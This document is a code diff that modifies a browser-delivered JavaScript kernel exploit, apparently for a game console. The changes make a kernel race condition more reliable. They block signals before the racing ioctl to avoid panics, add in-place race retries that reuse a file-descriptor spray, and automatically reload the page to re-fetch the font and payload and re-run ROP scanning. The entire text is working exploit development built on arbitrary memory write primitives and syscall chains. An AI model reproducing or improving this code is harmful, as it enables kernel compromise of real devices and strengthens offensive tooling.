@@ -1217,6 +1217,18 @@ function run(){
                   if(!highOk){ plog("X1408S-ABORT","himap"); return; }
 
                   var DA=PAD+0x900n;
+                  /* port fix (kernel panic): the DCE race park workers each
+                     call op=0 and can sleep in msleep("dceffmmi") inside the
+                     kernel. If that sleep is interrupted by a signal (EINTR/
+                     ERESTART) after rig2 already unlinked the object, the
+                     error path hits a NULL deref -> kernel panic / console
+                     shutdown. Block all signals with sigprocmask (syscall 340,
+                     SIG_SETMASK=3, 16 x 0xff) right before the op=0 ioctl in
+                     each park worker chain. This is the most common shutdown
+                     cause; other panic causes are not addressed.
+                     SIGMASK sits in a free PAD slot (FLGW=0x0c0, RBUF=0x100). */
+                  var SIGMASK=PAD+0x0d0n;
+                  RW.writeBytes(SIGMASK,[0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff]);
                   var sub1Setup=function(){ RW.write32(A1,1); RW.write16(A1+8n,0xa5a5); RW.write64(A1+0x10n,0n); RW.write64(A1+0x18n,0n); RW.write64(A1+0x20n,0n); RW.write64(A1+0x28n,0n); };
                   var sub0Orig=function(){ RW.write32(A1,0); RW.write64(A1+8n,0n); RW.write64(A1+0x10n,0n); RW.write64(A1+0x18n,0n); RW.write64(A1+0x20n,MBUF); RW.write64(A1+0x28n,0n); };
                   var parkRigs=[];
@@ -1280,7 +1292,14 @@ function run(){
                       RW.write64(pr.a0,BigInt(pid)<<32n); RW.write64(pr.a0+8n,0n); RW.write64(pr.a0+0x10n,0n);
                       zR(pr.da,0x30); RW.write32(pr.da,1); RW.write32(pr.da+4n,pid);
                       RW.write32(pr.flg,0); RW.write32(pr.flg+4n,0);
-                      wBuildCalls(pr.rig,[{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
+                      /* port fix (kernel panic): sigprocmask(SIG_SETMASK=3,
+                         SIGMASK, 0) blocks all signals before the op=0 ioctl.
+                         If the op=0 sleep is interrupted by a signal after
+                         rig2 unlinks the object, the kernel error path hits a
+                         NULL deref -> panic. Blocking signals prevents the
+                         interrupt. Return value is not saved; the ioctl below
+                         still saves its own. */
+                      wBuildCalls(pr.rig,[{num:340,args:[3n,SIGMASK,0n]},{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
                     }
                     sub1Setup();
                     wBuildCalls(rig1,[{num:54,args:[fd398,0xc0308203n,A1],save:rig1.F},{num:999,args:[],save:rig1.F+0x38n}],FLG2,0n,rig1.F+0x30n,0);
@@ -1326,26 +1345,46 @@ function run(){
                     return {pAll:allP,rvHold:rvHold,rvHold2:rvHold2,rvDel:rvDel,rvCre:rvCre,a8:a8v,a10:a10v,w2to:false,hto:false,holdMs:Date.now()-tH0,dtC:dtC,evH:evH,w2Ms:w2Ms,w2wms:-1,hwms:-1,rvDel2:rvDel2,rvCre2:rvCre2};
                   };
                   var idc=0x21, win=false;
-                  for(var att=0; att<1 && !win; att++){
+                  /* port fix (stability): the DCE race is timing-sensitive and on
+                     an unstable kernel a single attempt loses frequently. The
+                     original loop ran att<1 (one attempt) and the sub0_recreate
+                     branch below was dead code. Enable up to 3 in-place race
+                     attempts: each retry recreates the sub0 DCE context
+                     (att>0) and re-fires the race with the same fd spray, so a
+                     lost race gets a fresh chance without a full page reload.
+                     Only after all in-place attempts lose do we fall through to
+                     the full retry-reload below. */
+                  for(var att=0; att<3 && !win; att++){
                     var bound=128n;
-                    if(att===1){
+                    if(att>0){
                       var rb=await runErr(rig2,s2Lo,s2Hi,"sub0_recreate",0xc0308203n,sub0Orig,1800);
                       plog("X1408S-SUB0R","dt="+rb.dt+" rv=0x"+rb.rv.toString(16)+" to="+(rb.timeout?1:0));
                       if(rb.rv!==0n){ plog("X1408S-STOP","recreate failed"); break; }
                     }
                     var last=127n;
-                    plog("X1408S-PREFILL","skip bound=128 n=0 last=127");
-                    var fillLast=0n, fillAdd=0, fillAbort=false;
-                    for(var ff=0; ff<80; ff++){
-                      doSys(97,28n,2n,0n,0n,0n,pg398++);
-                      var fsfd=RW.read64(SCR);
-                      if(!(fsfd>=0n && fsfd<0x1000n)){ fillAbort=true; break; }
-                      if(fsfd>=128n){ fillAbort=true; break; }
-                      sprayFds.push(fsfd); sprayCalls.push({num:105,args:[fsfd,41n,51n,RBUF,2040n]});
-                      fillAdd++; fillLast=fsfd;
-                      if(fsfd>=127n) break;
+                    /* port fix (stability): the fd-spray prefill only runs on the
+                       first attempt. On retries (att>0) the fds sprayed by the
+                       first attempt are still open, so calling open() again
+                       would hit fd>=128 and abort the retry. Reuse the existing
+                       sprayFds/sprayCalls (declared outside the loop) for the
+                       in-place retries -- the spray is still valid. */
+                    if(att===0){
+                      plog("X1408S-PREFILL","skip bound=128 n=0 last=127");
+                      var fillLast=0n, fillAdd=0, fillAbort=false;
+                      for(var ff=0; ff<80; ff++){
+                        doSys(97,28n,2n,0n,0n,0n,pg398++);
+                        var fsfd=RW.read64(SCR);
+                        if(!(fsfd>=0n && fsfd<0x1000n)){ fillAbort=true; break; }
+                        if(fsfd>=128n){ fillAbort=true; break; }
+                        sprayFds.push(fsfd); sprayCalls.push({num:105,args:[fsfd,41n,51n,RBUF,2040n]});
+                        fillAdd++; fillLast=fsfd;
+                        if(fsfd>=127n) break;
+                      }
+                      if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
+                    } else {
+                      plog("X1408S-PREFILL","reuse spray n="+sprayCalls.length+" last="+sprayFds.length);
+                      if(sprayCalls.length<48){ plog("X1408S-ABORT","reuse spray too short n="+sprayCalls.length); return; }
                     }
-                    if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
@@ -1412,7 +1451,15 @@ function run(){
                     
                     var qHex=function(v){ return (v===null||v===undefined)?"null":"0x"+BigInt(v).toString(16); };
                     ;
-                    if(qMode===0){ plog("X1408S-NOWIN","sysent probe failed (qMode=0, race lost)"); return; } /* port fix: was a silent return -> spinner forever */
+                    /* port fix (stability): on an unstable kernel the DCE race
+                       loses frequently. A qMode===0 loss means the sysent probe
+                       failed -- the race did not win. Instead of giving up
+                       immediately, continue to the next in-place attempt (the
+                       loop runs up to 3). The sub0_recreate branch above
+                       rebuilds the DCE context for retries. Only after all
+                       in-place attempts lose do we fall through to the
+                       full retry-reload below. */
+                    if(qMode===0){ plog("X1408S-NOWIN","sysent probe failed (qMode=0, race lost) att="+att); continue; }
                     var qOutV=RBUF+0x40n, qOutL=RBUF+0x08n;
                     ;
                     /* port fix (speed): the kernel-R/W probe below is a cheap,
@@ -2034,7 +2081,15 @@ function run(){
                     ;
                     return;
                   }
-                  plog("X1408S-DONE","ok");
+                  /* port fix (stability): all in-place race attempts lost. Fall
+                     through to the full retry-reload (up to 5 page reloads)
+                     instead of falsely logging X1408S-DONE. The reload
+                     re-fetches font + payload, re-grooms, and re-scans ROP
+                     for a genuinely fresh attempt. */
+                  acAtt++;
+                  if(acCanRetry){ try{ sessionStorage.setItem("x1408s_try",""+acAtt); }catch(e){ acCanRetry=false; } }
+                  plog("X1408S-RETRY","inplace exhausted attempt="+acAtt);
+                  if(acCanRetry && acAtt<5){ setTimeout(function(){ location.reload(); }, 600); }
                   return;
                 } else {
                   
